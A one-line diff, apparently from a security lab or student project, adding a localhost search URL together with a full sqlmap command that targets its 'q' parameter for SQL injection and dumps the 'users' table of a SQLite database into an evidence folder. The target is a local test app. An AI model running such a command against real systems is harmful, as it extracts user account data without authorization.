@@ -1,0 +1,1 @@
+http://127.0.0.1:5000/search?q=cardio (GET)  # sqlmap/sqlmap.py -u http://127.0.0.1:5000/search?q=cardio --dbms=sqlite --batch --flush-session --threads=4 --dump -T users --output-dir=/downloads/cyberproject/evidence/sqlmap/session
